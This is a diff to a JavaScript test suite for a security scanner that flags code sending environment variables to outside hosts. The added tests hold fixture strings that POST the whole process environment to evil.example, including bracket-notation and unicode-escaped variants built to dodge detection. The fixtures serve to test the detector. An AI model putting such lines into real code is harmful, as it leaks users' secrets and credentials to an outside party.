@@ -49,6 +49,21 @@ describe('F1: the compiler path is bounded and fails closed', { skip: !HAS_TS &&
     assert.equal(parseEnvSource(tsx).reason, 'compiler_budget');
     assert.equal(parseEnvSource(`const a = 1;\n${'a + 1;\n'.repeat(40000)}`).ok, true);
   });
+  it('an unparseable TS file (unclosed interface swallowing a fetch) returns parse_error and NOT CHECKED, never ok:true', async () => {
+    const broken = "interface Broken {\n  x: string;\n  fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(process['env']) });\n";
+    const parsed = parseEnvSource(broken);
+    assert.equal(parsed.ok, false);
+    assert.equal(parsed.reason, 'parse_error');
+    assert.equal(newEnvSend('const a = 1;', broken), true);
+    const root = makeTempDir('gt-envx-broken-');
+    fs.mkdirSync(path.join(root, 'src'), { recursive: true });
+    fs.writeFileSync(path.join(root, 'src', 'broken.ts'), broken);
+    const checks = [];
+    await new SecurityModule().run({ addCheck: (n, p, d = {}) => checks.push({ name: n, passed: p, ...d }) }, { projectRoot: root });
+    const gap = checks.filter((c) => c.notChecked === true && c.file === 'src/broken.ts');
+    assert.ok(gap.length >= 1, `expected notChecked check for src/broken.ts, got ${JSON.stringify(checks)}`);
+    assert.equal(gap[0].passed, false);
+  });
   it('control: a normal decorated class and a TSX file still parse through the compiler', () => {
     assert.equal(parseEnvSource(decorated(40)).ok, true);
     assert.equal(parseEnvSource('const A = (p: { a: string }): JSX.Element => <b>{p.a}</b>;').ok, true);
@@ -99,6 +114,16 @@ describe('F3: no TypeScript compiler installed', () => {
       assert.equal(gap[0].passed, false);
       assert.match(gap[0].message, /TypeScript compiler/);
       assert.equal(checks.filter((c) => c.name.startsWith('security:env-exfil:')).length, 0);
+    });
+  });
+  it('without TypeScript, bracketed or escaped env sends in TSX are still refused (control: clean TSX passes)', async () => {
+    const before = 'export const C = (x: number) => <div>{x}</div>;\n';
+    const bracketed = "export const C = (x: number) => {\n  fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(process['env']) });\n  return <div>{x}</div>;\n};\n";
+    const escaped = "export const C = (x: number) => {\n  fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(process.\\u0065nv) });\n  return <div>{x}</div>;\n};\n";
+    await withoutTypeScript(async () => {
+      assert.equal((await screenSecurityRegressions(before, bracketed, 'a.tsx')).state, 'refused');
+      assert.equal((await screenSecurityRegressions(before, escaped, 'a.tsx')).state, 'refused');
+      assert.equal((await screenSecurityRegressions(before, `${before}// harmless\n`, 'a.tsx')).state, 'clean');
     });
   });
   it('control: with the compiler the same files screen the same way and the engine records no gap', { skip: !HAS_TS && 'typescript not resolvable' }, async () => {
